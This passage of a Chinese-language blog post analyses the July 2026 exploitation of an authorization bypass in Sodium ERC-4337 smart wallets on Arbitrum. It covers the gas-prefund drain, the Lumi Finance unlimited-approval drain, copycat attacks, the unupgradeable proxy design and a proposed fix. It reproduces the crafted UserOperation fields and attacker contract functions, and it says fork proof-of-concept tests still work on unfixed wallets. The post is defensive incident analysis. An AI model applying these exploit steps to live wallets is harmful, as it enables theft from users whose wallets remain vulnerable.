+<li>B 单独调用公开的 <code>EntryPoint.handleOps([userOp], beneficiary=B)</code>。</li>
+<li><code>checkValidSodiumSignature</code> 得到签名有效的结果，且 <code>signer == sessionKey</code>；在 <code>_authProof</code> 尚未验证时，<code>_validateSignature</code> 便返回 <code>validationData == 0</code>，表示账户验证成功。</li>
+<li>验证阶段支付 prefund。EntryPoint 把 <code>actualGasCost</code> 打给合约 B。</li>
+<li><code>callGasLimit = 0</code> 时，业务执行失败，真正的 <code>_authProof</code> 检查没有机会完成。</li>
+<li>循环结束后，B <code>SELFDESTRUCT</code>，把累积的 ETH 转给攻击者 EOA <code>0x7bD736631Afbe1d3795a94F60574f7fA0aE89347</code>。</li>
+</ol>
+<p>次日的代币路径复用同一处验证绕过，但 UserOperation 字段不同：<code>paymasterAndData</code> 指向恶意 Paymaster，验证阶段触发 <code>_approvePaymasterToken</code>，再在独立交易中 <code>transferFrom</code>。那条路径见 5.2，不属于 7 月 12 日这笔主交易。</p>
+<h4 id="5-1-8-攻击规模与经济结果"><a href="#5-1-8-攻击规模与经济结果" class="headerlink" title="5.1.8 攻击规模与经济结果"></a>5.1.8 攻击规模与经济结果</h4><p>主攻击交易不是外层一次性提交 <code>ops[300]</code>，而是由合约 B 在同一笔交易内连续发起 300 次 <code>handleOps([userOp], beneficiary=B)</code>。全部 300 条 <code>UserOperationEvent</code> 均为 <code>success = false</code>，但 <code>actualGasCost</code> 总和为 <strong>11.761122296529424 ETH</strong>，与公开情报中的 11.76 ETH 精确吻合。合约 B 字节码中硬编码的 300 个目标地址见 <a href="/lab/sodium-erc4337/data/victims_300_from_bytecode.txt"><code>data/victims_300_from_bytecode.txt</code></a>。</p>
+<p>攻击者随后连续使用“CREATE 一次性合约 → 抽取 → 自毁”的模式。随着受害钱包在 EntryPoint 中的押金耗尽，后续单笔收益递减为 2.51、1.50、0.87、0.49、0.29 ETH等。首笔交易约 2.4 秒后，跟风地址开始复制同类字节码。7 月 12 日共发生 28 笔批量攻击交易，涉及 8 个攻击者 EOA，合计抽出 <strong>17.75 ETH</strong>。</p>
+<p>对全部 8,837 个 Sodium 历史钱包的 <code>implementation</code> slot 扫描显示，链上存在两份几乎完全相同的 <code>Sodium.sol</code> 实现字节码，仅有编译器 codegen 差异，签名校验逻辑一致，且部署区块范围大量重叠。这 300 个目标中有 3 个绑定另一份实现，同样扣款成功，证明两份实现均可利用，而非“漏洞版与修复版”。</p>
+<h3 id="5-2-2026-07-13-Lumi-Finance-无限授权搬空"><a href="#5-2-2026-07-13-Lumi-Finance-无限授权搬空" class="headerlink" title="5.2 2026-07-13 Lumi Finance 无限授权搬空"></a>5.2 2026-07-13 Lumi Finance 无限授权搬空</h3><p>次日，同一个钱包授权绕过漏洞被用来搬代币，而不是抽 gas。整次攻击分成两步对应两笔独立交易：第一步调用公开的 <code>EntryPoint.handleOps</code>，在验证阶段给恶意合约写下无限 <code>approve</code>；第二步另发一笔普通交易，用标准 ERC-20 <code>transferFrom</code> 把余额转走。授权交易是 <a target="_blank" rel="noopener" href="https://arbiscan.io/tx/0x630654fb1c8914405cf81bb02f091b049f19403a152f624f7b8a00c7724c6604"><code>0x630654fb...4c6604</code></a>，由 EOA <code>0xce1a3bb0b98d0d90c7dd0620ab86c9a771888d88</code> 发起；搬空交易是 <a target="_blank" rel="noopener" href="https://arbitrum.blockscout.com/tx/0x1cdba4c3f9c925e6d03ce8d07965a7521ee4e7258f6c5eeae8a7998886c2b9f0"><code>0x1cdba4c3...c2b9f0</code></a>。</p>
+<p>恶意合约 <a target="_blank" rel="noopener" href="https://arbiscan.io/address/0x56362412ae17cac443aafbab4289946ad958e8a1"><code>0x56362412...8e8a1</code></a> 在两步里都要用，同时充当四个身份：恒返回有效值的 ERC-1271 签名人、被提议的 <code>sessionKey</code>、<code>paymasterAndData</code> 里自称的 Paymaster，以及第二步调用 <code>transferFrom</code> 的搬钱人。</p>
+<p>与 5.1 不同，这一步不依赖钱包里的原生 ETH 或 EntryPoint deposit。<code>paymasterAndData</code> 一旦指向恶意合约，EntryPoint 就按 Paymaster 代付处理，传给 <code>validateUserOp</code> 的 <code>missingAccountFunds</code> 为 <code>0</code>。目标仍须是 Sodium 钱包、nonce 填对、<code>isSafe</code> 能过，并且钱包里确有可被授权的代币。</p>
+<p><img src="/lab/sodium-erc4337/picture/5.2.png" alt="授权搬空"></p>
+<h4 id="5-2-1-第一步：验证阶段落地无限授权"><a href="#5-2-1-第一步：验证阶段落地无限授权" class="headerlink" title="5.2.1 第一步：验证阶段落地无限授权"></a>5.2.1 第一步：验证阶段落地无限授权</h4><p>第一步目标不是把代币转走，而是让受害钱包对恶意合约留下一笔额度等于 <code>type(uint256).max</code> 的 ERC-20 授权。这笔授权写在 <code>validateUserOp</code> 里，业务执行随后失败，但已经写下的 <code>approve</code> 不会被撤销。</p>
+<p><img src="/lab/sodium-erc4337/picture/5.2.1.png" alt="第一步"></p>
+<p>恶意合约方法 <code>0x363e464b</code> 为每个目标读取正确 nonce，构造未经钱包授权的 <code>UserOperation</code>，再直接调用 <code>EntryPoint.handleOps</code>。代表性字段如下：</p>
+<table>
+<thead>
+<tr>
+<th>字段</th>
+<th>该路径的实际取值</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>sender</code></td>
+<td>受害 Sodium Proxy</td>
+</tr>
+<tr>
+<td><code>callData</code></td>
+<td><code>executeWithSodiumAuthSession</code>；<code>AddSession.sessionKey = 0x56362412...8e8a1</code>；<code>_authProof = 0x</code>；<code>Transaction[] = []</code></td>
+</tr>
+<tr>
+<td><code>callGasLimit</code></td>
+<td><code>0</code></td>
+</tr>
+<tr>
+<td><code>verificationGasLimit</code></td>
+<td><code>800,000</code>（需覆盖签名校验与随后的 <code>approve</code>）</td>
+</tr>
+<tr>
+<td><code>paymasterAndData</code></td>
+<td>恶意合约地址 + <code>0x095ea7b3</code> + USDT0 地址，共 44 字节</td>
+</tr>
+<tr>
+<td><code>signature</code></td>
+<td>类型 <code>0x01</code>、<code>signer</code> 为同一恶意合约</td>
+</tr>
+</tbody></table>
+<p><code>paymasterAndData</code> 的布局是：前 20 字节自称 Paymaster，中间 4 字节为 <code>approve(address,uint256)</code> 的选择器 <code>0x095ea7b3</code>，后 20 字节为被授权代币。攻击者让 <code>signer == AddSession.sessionKey == Paymaster ==</code> 同一合约，并把 <code>callGasLimit</code> 设为 <code>0</code>。</p>
+<p>签名绕过与 5.1.4 相同：<code>checkValidSodiumSignature</code> 读取攻击者填写的 <code>signer</code>，恶意合约恒返回 ERC-1271 magic value，<code>_validateSignature</code> 再确认 <code>sessionKey == signer</code> 且默认 <code>isSafe == true</code>，于是返回 <code>validationData == 0</code>。<code>_authProof</code> 此时仍未验证。</p>
+<p>与 5.1 的分叉发生在验证阶段末尾。<code>validateUserOp</code> 在签名校验之后无条件调用 <code>_approvePaymasterToken</code>。Sodium 还定义了一份自己的 <code>IERC20Paymaster</code> 接口，用来向自称的 Paymaster 询问“最少要批多少、建议批多少”；真正的 ERC-20 <code>approve</code> 就按这个返回值去写：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br></pre></td><td class="code"><pre><span class="line">function _approvePaymasterToken(UserOperation calldata userOp) private &#123;</span><br><span class="line">    bytes calldata paymasterAndData = userOp.paymasterAndData;</span><br><span class="line">    if (paymasterAndData.length != 20 + 4 + 20) &#123;</span><br><span class="line">        return;</span><br><span class="line">    &#125; else if (bytes4(paymasterAndData[20:24]) == bytes4(0x095ea7b3)) &#123;</span><br><span class="line">        IERC20Paymaster paymaster = IERC20Paymaster(</span><br><span class="line">            address(bytes20(paymasterAndData[:20]))</span><br><span class="line">        );</span><br><span class="line">        IERC20Metadata payToken = IERC20Metadata(</span><br><span class="line">            address(bytes20(paymasterAndData[24:]))</span><br><span class="line">        );</span><br><span class="line">        (uint256 miniAllowance, uint256 suggestApproveValue) = paymaster</span><br><span class="line">            .getTokenAllowanceCast(payToken);</span><br><span class="line">        if (</span><br><span class="line">            payToken.allowance(address(this), address(paymaster)) &lt;</span><br><span class="line">            miniAllowance</span><br><span class="line">        ) &#123;</span><br><span class="line">            payToken.approve(address(paymaster), suggestApproveValue);</span><br><span class="line">        &#125;</span><br><span class="line">    &#125;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+
+<p><code>paymasterAndData</code> 中的地址完全由调用方填写，没有白名单或独立签名校验。代码只检查长度和选择器是否为 <code>approve(address,uint256)</code>，随后把恶意地址当成可信 Paymaster，询问它应批准多少额度，并原样调用 <code>approve</code>。恶意 Paymaster 不需要复杂逻辑：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line">function getTokenAllowanceCast(IERC20Metadata)</span><br><span class="line">    external</span><br><span class="line">    pure</span><br><span class="line">    returns (uint256 miniAllowance, uint256 suggestApproveValue)</span><br><span class="line">&#123;</span><br><span class="line">    return (1, type(uint256).max);</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+
+<p><code>miniAllowance = 1</code> 使授权判断恒成立，<code>suggestApproveValue = type(uint256).max</code> 把额度拉满。EntryPoint 随后还会对 <code>paymasterAndData[:20]</code> 调用 <code>validatePaymasterUserOp</code>；恶意合约同样返回验证通过。账户与 Paymaster 两份 <code>validationData</code> 均解析为 <code>aggregator = address(0)</code>，因此 5.1.4 所述的 <code>AA24</code> 回滚阀门不会触发，验证阶段已经写入的 <code>approve</code> 被保留。</p>
+<p>这一步里，“最终执行”仍须分成两个阶段看：</p>
+<p><strong>账户验证阶段已经发生的事：</strong></p>
+<ul>
+<li><code>_validateSignature</code> 返回 <code>0</code>；</li>
+<li><code>_approvePaymasterToken</code> 对攻击者指定的代币执行 <code>approve(恶意合约, type(uint256).max)</code>；</li>
+<li>EntryPoint 把恶意合约当作 Paymaster 验证通过。</li>
+</ul>
+<p><strong>业务执行阶段试图发生的事：</strong></p>
+<ul>
+<li>EntryPoint 按 <code>callData</code> 调用 <code>executeWithSodiumAuthSession</code>；</li>
+<li><code>callGasLimit = 0</code> 时该调用立即失败，真正的 <code>_authProof</code> 检查没有机会完成。</li>
+</ul>
+<p>因此第一步 UserOperation 的业务执行失败，并不撤销已经落地的无限授权。代币这时还在受害钱包里；攻击者拿到的是以后随时可以动用的额度。</p>
+<h4 id="5-2-2-第二步：独立交易-transferFrom-搬空"><a href="#5-2-2-第二步：独立交易-transferFrom-搬空" class="headerlink" title="5.2.2 第二步：独立交易 transferFrom 搬空"></a>5.2.2 第二步：独立交易 transferFrom 搬空</h4><p>第二步不再经过 Sodium 或 EntryPoint。攻击者另发一笔普通交易，调用恶意合约方法 <code>0x96e676e5</code>，对第一步已经拿到无限授权的钱包执行标准 ERC-20 <code>transferFrom</code>，把余额转走。链上合约未开源，该方法的逻辑等价于：</p>
+<p><img src="/lab/sodium-erc4337/picture/5.2.2.png" alt="第二步"></p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">function drainAllFrom(IERC20Metadata token, address owner, address to) external &#123;</span><br><span class="line">    uint256 balance = token.balanceOf(owner);</span><br><span class="line">    require(token.transferFrom(owner, to, balance), &quot;transferFrom failed&quot;);</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+
+<p>代币合约只检查 <code>allowance</code> 是否足够。第一步已经把额度写成 <code>uint256</code> 最大值，因此这一步不再需要伪造签名、构造 UserOperation，或再次进入钱包验证逻辑。</p>
+<p>约 73 分钟窗口内，攻击者通过 <strong>5 份与主恶意合约字节码完全相同的克隆合约</strong>，累计获得 <strong>3,751 个</strong>不同 Sodium 钱包的 USDT0 无限授权，远高于公开报道中“208 个实际被搬空”的数量。其余钱包当时没有值钱代币，但授权持续有效，直至用户撤销或官方修复。5 份克隆中 4 份由 Lumi 主攻击者批量部署，1 份由跟风者复制。</p>
+<p>两次重点事件用的是同一个钱包授权绕过漏洞，只是验证阶段的资产出口不同：7 月 12 日走标准 gas 预付，7 月 13 日走 Sodium 自定义的 Paymaster 授权。gas 路径会随余额耗尽而自然衰减；无限授权不会，这是 5.4 仍须单独跟踪 ERC-20 风险的原因。同类 Paymaster 授权路径的本地 fork 测试见 <a href="/lab/sodium-erc4337/poc/test/Sodium0713PaymasterApproveDrainFork.t.sol"><code>poc/test/Sodium0713PaymasterApproveDrainFork.t.sol</code></a>：它针对攻击后仍绑定漏洞实现、仍持有 LUA 的存量钱包，证明这条路径在较新快照上仍可走通，不是对 7 月 13 日原交易的逐字节重放。</p>
+<h3 id="5-3-一个月的跟风攻击"><a href="#5-3-一个月的跟风攻击" class="headerlink" title="5.3 一个月的跟风攻击"></a>5.3 一个月的跟风攻击</h3><p><img src="/lab/sodium-erc4337/picture/5.3.png" alt="一个月的攻击"></p>
+<p>攻击字节码公开后，其他地址可以复制相同模式，继续攻击尚未处理的漏洞钱包。随后一个月的批量活动如下：</p>
+<table>
+<thead>
+<tr>
+<th>日期</th>
+<th>批量交易数</th>
+<th>攻击者数（EOA）</th>
+<th>涉及 UserOp</th>
+<th>提取 ETH</th>
+<th>备注</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>2026-07-12</td>
+<td>28</td>
+<td>8</td>
+<td>6,773</td>
+<td>17.75</td>
+<td>原始攻击日</td>
+</tr>
+<tr>
+<td>2026-07-13</td>
+<td>274</td>
+<td>10</td>
+<td>18,411</td>
+<td>0.36</td>
+<td>Lumi Finance 无限授权当天，叠加大量 gas 扫尾</td>
+</tr>
+<tr>
+<td>2026-07-14</td>
+<td>5</td>
+<td>3</td>
+<td>349</td>
+<td>0.005</td>
+<td>尾声</td>
+</tr>
+<tr>
+<td>2026-07-15～08-02</td>
+<td>0</td>
+<td>0</td>
+<td>0</td>
+<td>0</td>
+<td>18 天无批量活动</td>
+</tr>
+<tr>
+<td>2026-08-03</td>
+<td>3</td>
+<td>1</td>
+<td>714</td>
+<td>0.0044</td>
+<td>18 天空窗后，新地址重新出手</td>
+</tr>
+<tr>
+<td>2026-08-05</td>
+<td>1</td>
+<td>1</td>
+<td>21</td>
+<td>0.00007</td>
+<td>又一个新地址</td>
+</tr>
+<tr>
+<td>2026-08-06</td>
+<td>1</td>
+<td>1</td>
+<td>250</td>
+<td>0.0006</td>
+<td>gas 抽取与 250 个钱包 USDT0 无限授权组合攻击</td>
+</tr>
+</tbody></table>
+<p>2026 年 8 月 10 日对 8 月 6 日后的约 140 万个区块进行增量复查，未发现新的批量 UserOp 活动或 USDT0 无限授权。这并不代表威胁消失，而是 ETH 路径的经济动机已接近枯竭。</p>
+<h3 id="5-4-经济结局"><a href="#5-4-经济结局" class="headerlink" title="5.4 经济结局"></a>5.4 经济结局</h3><p>gas &#x2F; ETH 这条路径到 8 月已经枯竭。2026 年 8 月 10 日扫描全部 8,837 个钱包，原生 ETH 与 EntryPoint deposit 合计只剩约 <strong>0.00435 ETH</strong>。可偷的余额集中在 7 月 12 日被拿走：当天共抽出 17.75 ETH；5.3 中那些随后复制同一手法的地址，只能在越来越少的残值上动手。到 8 月 10 日，这条路径还能从受害者钱包里抽走的 ETH 只剩这一点，再发一轮批量洗劫也赚不到有意义的钱。</p>
+<p>gas&#x2F;ETH 与 ERC-20 授权的风险性质不同：</p>
+<table>
+<thead>
+<tr>
+<th>维度</th>
+<th>gas &#x2F; 原生 ETH 路径</th>
+<th>ERC-20 无限授权路径</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>是否自然衰减</td>
+<td>会，余额耗尽后动机消失</td>
+<td>不会，持续到用户撤销或官方修复</td>
+</tr>
+<tr>
+<td>2026-08-10 状态</td>
+<td>全网约剩 0.004 ETH，基本无利可图</td>
+<td>约 3,100 个钱包仍有未撤销 USDT0 无限授权（7 月 13 日约 2,872 个 + 8 月 6 日新增 250 个，去重后无重叠）</td>
+</tr>
+<tr>
+<td>后续关注度</td>
+<td>较低</td>
+<td>仍需关注，钱包收到代币后可随时被 <code>transferFrom</code></td>
+</tr>
+</tbody></table>
+<p>真正未随时间衰减的风险，不是 ETH，而是 7 月 13 日和 8 月 6 日留下的数千笔无限授权。</p>
+<h2 id="6-为什么漏洞至今没有被修复"><a href="#6-为什么漏洞至今没有被修复" class="headerlink" title="6. 为什么漏洞至今没有被修复"></a>6. 为什么漏洞至今没有被修复</h2><p>对全部 8,837 个历史 Sodium 钱包的存储槽逐一读取后可以确认，Sodium 的代理并非标准 EIP-1967 代理：标准 implementation slot 为零，它使用<strong>钱包自身地址</strong>作为存储 <code>implementation</code> 的 slot key。</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">cast storage &lt;wallet&gt; &lt;wallet&gt; --rpc-url https://arb1.arbitrum.io/rpc</span><br><span class="line"><span class="comment"># =&gt; 0x000000000000000000000000b5bc46df04dee31d219e7664122e29eed9506b8b</span></span><br></pre></td></tr></table></figure>
+
+<p>setter 发现该 slot 非零后会 <code>revert(&quot;Implementation already set&quot;)</code>。这是一次性初始化，而不是可升级代理。每个 Sodium 钱包从部署时起就永久绑定一份 <code>Sodium.sol</code> 实现，官方没有批量升级存量钱包的合约能力；可行补救只能是用户迁移资产到新钱包地址。</p>
+<p>代理源码显示该结论并非基于命名推断：实现地址以 <code>address(this)</code> 作为 storage slot 写入，且仅允许从零地址设置一次；fallback 之后始终委托给该固定实现。</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br></pre></td><td class="code"><pre><span class="line">function setImpl(address _implementation) external &#123;</span><br><span class="line">    require(_implementation != address(0), &quot;Invalid implementation address&quot;);</span><br><span class="line">    address oldImplementation;</span><br><span class="line">    assembly &#123;</span><br><span class="line">        oldImplementation := sload(address())</span><br><span class="line">    &#125;</span><br><span class="line">    require(oldImplementation == address(0), &quot;Implementation already set&quot;);</span><br><span class="line">    assembly &#123;</span><br><span class="line">        sstore(address(), _implementation)</span><br><span class="line">    &#125;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+
+<p>截至 2026 年 8 月 7 日，即攻击发生 26 天后，三项可能随修复变化的旁路组件均未改变：标准 EIP-1967 <code>OpValidator</code> 代理实现未变，<code>SodiumAuth</code> 实现未变，Factory 字节码未变。Factory 在攻击后没有新的钱包部署事件，官方 SDK（<code>@0xsodium/</code> 系列 npm 包）也没有发布新版本。</p>
+<p>在攻击后的最新区块 <code>492946771</code>（距攻击 29 天）上，Foundry fork 对真实存量钱包 <a target="_blank" rel="noopener" href="https://arbiscan.io/address/0x5929BbfE76d4cf28A99D414b5d69B064902Eda61"><code>0x5929BbfE76d4cf28A99D414b5d69B064902Eda61</code></a>（不在 7 月 12 日主交易的 300 个目标中）进行了动态复现。测试见 <a href="/lab/sodium-erc4337/poc/test/SodiumLatestSnapshotTakeover.t.sol"><code>poc/test/SodiumLatestSnapshotTakeover.t.sol</code></a>。使用攻击者控制且恒返回 magic value 的 ERC-1271 signer，并令 <code>sessionKey == signer</code> 后，<code>validateUserOp</code> 仍返回 <code>0</code>，<code>handleOps</code> 仍能把预付 gas 结算给攻击者指定的 <code>beneficiary</code>，4 个测试用例全部通过。</p>
+<p>静态字节码、组件状态和 fork PoC 的证据相互印证：<strong>漏洞代码没有被修复，只是首轮攻击已抽干最易获取的资金。</strong></p>
+<h2 id="7-反思"><a href="#7-反思" class="headerlink" title="7. 反思"></a>7. 反思</h2><p>ERC-4337 的“验证阶段先确认、后清算”是否天然不安全？答案是否定的：协议保护 Bundler 的经济激励本身合理，问题在于它把“信任如何建立”完全交由钱包实现，却没有为验证阶段可能产生的资产影响提供统一安全护栏。</p>
+<p>本案中，同一钱包授权绕过漏洞先后撬动了协议标准要求的 gas 预付和项目额外加入的 Paymaster 授权。攻击者提供的 ERC-1271 签名在标准语义下确实有效；漏洞在于钱包授权有效性尚未成立时，<code>_validateSignature</code> 仍返回 <code>validationData == 0</code>（账户验证成功）。因此，这两类验证阶段副作用都被 EntryPoint 接受，也不会因后续业务执行失败而自动消失。</p>
+<p>最小修复应首先消除验证阶段中不必要的授权副作用，并让会话 proof 在返回 <code>validationData == 0</code>（账户验证成功）之前完成校验。以下示例表达这一安全边界；生产实现还应使用严格的 calldata 解码、有效期检查与针对异常 proof 的明确 revert 策略。</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br></pre></td><td class="code"><pre><span class="line">function validateUserOp(</span><br><span class="line">    UserOperation calldata userOp,</span><br><span class="line">    bytes32 userOpHash,</span><br><span class="line">    uint256 missingAccountFunds</span><br><span class="line">) external returns (uint256) &#123;</span><br><span class="line">    _requireFromEntryPoint();</span><br><span class="line">    uint256 validationData = _validateSignatureAndSessionProof(userOp, userOpHash);</span><br><span class="line">    if (validationData != 0) return validationData;</span><br><span class="line"></span><br><span class="line">    _validateNonce(userOp.nonce);</span><br><span class="line">    _payPrefund(missingAccountFunds);</span><br><span class="line">    // 不在验证阶段根据任意 userOp.paymasterAndData 写入 ERC-20 allowance。</span><br><span class="line">    return 0;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+
+<p>由此得到三点反思：</p>
+<ul>
+<li><strong>验证阶段应遵循最小特权。</strong> 授权、转账和持久状态写入不应无条件放在 <code>validateUserOp</code> 中，尤其不能发生在钱包授权有效性尚未由可信凭证确认之前。标准要求的签名、nonce、gas 预付已是“必要之恶”，<code>_approvePaymasterToken</code> 则进一步扩大了风险边界。</li>
+<li><strong>应专门审计“自证式”校验。</strong> 若安全判断中的变量都来自同一个不可信输入源，那么变量之间再自洽也不能证明真实授权。至少一个决定性条件必须来自攻击者无法伪造的外部凭证。</li>
+<li><strong>一次性初始化代理是双刃剑。</strong> 它降低了升级权限被劫持导致批量沦陷的风险，但也使官方在漏洞发生后失去批量止损能力。本案中，全部 8,837 个已部署的 Sodium 代理都绑定在两份漏洞实现之一上，官方无法批量升级，用户只能自行迁移。</li>
+</ul>
+<h2 id="附录：关键链上-代码索引"><a href="#附录：关键链上-代码索引" class="headerlink" title="附录：关键链上&#x2F;代码索引"></a>附录：关键链上&#x2F;代码索引</h2><p>本附录分三部分：链上地址与交易、官方链下材料，以及本文同目录下实际用到的本地附件。本地路径均相对本文件所在的 <code>sodium-erc4337-验证阶段授权绕过全景复盘/</code> 目录。</p>
+<h3 id="链上地址与交易"><a href="#链上地址与交易" class="headerlink" title="链上地址与交易"></a>链上地址与交易</h3><ul>
+<li><code>Sodium.sol</code>（主漏洞实现，8,626 个钱包）：<a target="_blank" rel="noopener" href="https://arbiscan.io/address/0xb5bc46df04dee31d219e7664122e29eed9506b8b">0xb5bc46df04dee31d219e7664122e29eed9506b8b</a></li>
+<li>第二份漏洞实现（同一源码另一次编译，211 个钱包）：<a target="_blank" rel="noopener" href="https://arbiscan.io/address/0x46516e846ccba95fefc8da6a3cbab875367e5c46">0x46516e846ccba95fefc8da6a3cbab875367e5c46</a></li>
+<li><code>SodiumAuth</code>(MPC 授权证明核验)：<a target="_blank" rel="noopener" href="https://arbiscan.io/address/0x8987ECEa30337FD2ebC5A07Da0cc6EFFCc051BE6">0x8987ECEa30337FD2ebC5A07Da0cc6EFFCc051BE6</a></li>
+<li>Sodium Factory：<a target="_blank" rel="noopener" href="https://arbiscan.io/address/0x5Eb4bcAEB78a7a765FA3F7285eE6B3E08CCB2c09">0x5Eb4bcAEB78a7a765FA3F7285eE6B3E08CCB2c09</a>（<a target="_blank" rel="noopener" href="https://arbiscan.io/tx/0x7e95890c84518dea5aa0f9eb505e3f7d77b73e0e8222e65675af80b25e428de0">2023-10-21 部署交易</a>）</li>
+<li>产品登录页：<a target="_blank" rel="noopener" href="https://wallet.sodiums.org/">wallet.sodiums.org</a></li>
+<li>ERC-4337 EntryPoint（v0.6）：<a target="_blank" rel="noopener" href="https://arbiscan.io/address/0x5FF137D4b0FDCD49DcA30c7CF57E578a026d2789">0x5FF137D4b0FDCD49DcA30c7CF57E578a026d2789</a></li>
+<li>7 月 12 日主攻击交易：<a target="_blank" rel="noopener" href="https://arbiscan.io/tx/0x738995176c3bbd22f8deabd7a1e6b89a044231781b39aa2f350897535e6d7bc1">0x738995176c3bbd22f8deabd7a1e6b89a044231781b39aa2f350897535e6d7bc1</a></li>
+<li>7 月 13 日 Lumi Finance 授权交易：<a target="_blank" rel="noopener" href="https://arbiscan.io/tx/0x630654fb1c8914405cf81bb02f091b049f19403a152f624f7b8a00c7724c6604">0x630654fb1c8914405cf81bb02f091b049f19403a152f624f7b8a00c7724c6604</a></li>
+<li>7 月 13 日 Lumi Finance 搬空交易：<a target="_blank" rel="noopener" href="https://arbitrum.blockscout.com/tx/0x1cdba4c3f9c925e6d03ce8d07965a7521ee4e7258f6c5eeae8a7998886c2b9f0">0x1cdba4c3f9c925e6d03ce8d07965a7521ee4e7258f6c5eeae8a7998886c2b9f0</a></li>
+</ul>
+<h3 id="官方链下材料"><a href="#官方链下材料" class="headerlink" title="官方链下材料"></a>官方链下材料</h3><ul>
+<li><a target="_blank" rel="noopener" href="https://sodiums.gitbook.io/sodium-documentation/overview/key-management">Key Management 文档</a>（GitBook，访问于 2026-08-25）</li>
+<li><a target="_blank" rel="noopener" href="https://medium.com/@sodiums_org/mpc-wallets-revolutionizing-digital-asset-security-and-user-experience-85359986bcfb">MPC Wallets: Revolutionizing Digital Asset Security and User Experience</a>（Sodium Wallet 官方 Medium，2023-07-17）</li>
+</ul>
+<p>两者均非正式白皮书，不作为链上行为的证据。</p>
+<h3 id="本地附件"><a href="#本地附件" class="headerlink" title="本地附件"></a>本地附件</h3><ul>
+<li>Sodium 钱包开源源码：<a href="/lab/sodium-erc4337/sodium/"><code>sodium/</code></a>（入口 <a href="/lab/sodium-erc4337/sodium/contracts/Sodium.sol"><code>sodium/contracts/Sodium.sol</code></a>）</li>
+<li>链上未开源实现的反编译：<a href="/lab/sodium-erc4337/sodium/decompiled/"><code>sodium/decompiled/</code></a>（<code>SodiumAuth.verifyProof</code>、<code>UserOperationValidator.validateUserOp</code>）</li>
+<li>对照 AA 钱包的链上核验源码：<a href="/lab/sodium-erc4337/aa-wallets/"><code>aa-wallets/</code></a>（溯源清单 <a href="/lab/sodium-erc4337/aa-wallets/MANIFEST.md"><code>aa-wallets/MANIFEST.md</code></a>）</li>
+<li>对照分析：<a href="/lab/sodium-erc4337/aa-wallets/aa_wallets_session_key_correct_implementations.md">会话密钥新增授权的正确实现：Biconomy、ZeroDev Kernel、Modular Account v1、v2 与 Nexus + SmartSession 链上代码核验</a></li>
+<li>可运行 Foundry 工程：<a href="/lab/sodium-erc4337/poc/"><code>poc/</code></a>（<a href="/lab/sodium-erc4337/poc/foundry.toml"><code>foundry.toml</code></a>、<a href="/lab/sodium-erc4337/poc/remappings.txt"><code>remappings.txt</code></a>）</li>
+<li>第 4 章 gas 预付 fork PoC：<a href="/lab/sodium-erc4337/poc/test/SodiumPrefundDrain.t.sol"><code>poc/test/SodiumPrefundDrain.t.sol</code></a>；辅助合约 <a href="/lab/sodium-erc4337/poc/src/PoCHelpers.sol"><code>poc/src/PoCHelpers.sol</code></a></li>
+<li>第 5.2 节 Paymaster 授权路径的现状 fork PoC：<a href="/lab/sodium-erc4337/poc/test/Sodium0713PaymasterApproveDrainFork.t.sol"><code>poc/test/Sodium0713PaymasterApproveDrainFork.t.sol</code></a></li>
+<li>第 6 章攻击后最新快照 fork PoC：<a href="/lab/sodium-erc4337/poc/test/SodiumLatestSnapshotTakeover.t.sol"><code>poc/test/SodiumLatestSnapshotTakeover.t.sol</code></a></li>
+<li>7 月 12 日主交易 300 个目标地址：<a href="/lab/sodium-erc4337/data/victims_300_from_bytecode.txt"><code>data/victims_300_from_bytecode.txt</code></a></li>
+<li>文中插图：<a href="/lab/sodium-erc4337/picture/"><code>picture/</code></a></li>
+</ul>
+
+    </div>
+
+    
+    
+    
+
+    <footer class="post-footer">
+          <div class="post-tags">
+              <a href="/tags/ERC-4337/" rel="tag"># ERC-4337</a>
+              <a href="/tags/%E6%99%BA%E8%83%BD%E5%90%88%E7%BA%A6%E9%92%B1%E5%8C%85/" rel="tag"># 智能合约钱包</a>
+          </div>
+
+        
+
+    </footer>
+  </article>
+</div>
+
+
+
+
+
+
+</div>
+  </main>
+
+  <footer class="footer">
+    <div class="footer-inner">
+
+  <div class="copyright">
+    &copy; 2022 – 
+    <span itemprop="copyrightYear">2026</span>
+    <span class="with-love">
+      <i class="fa fa-heart"></i>
+    </span>
+    <span class="author" itemprop="copyrightHolder">Cao Congyu</span>
+  </div>
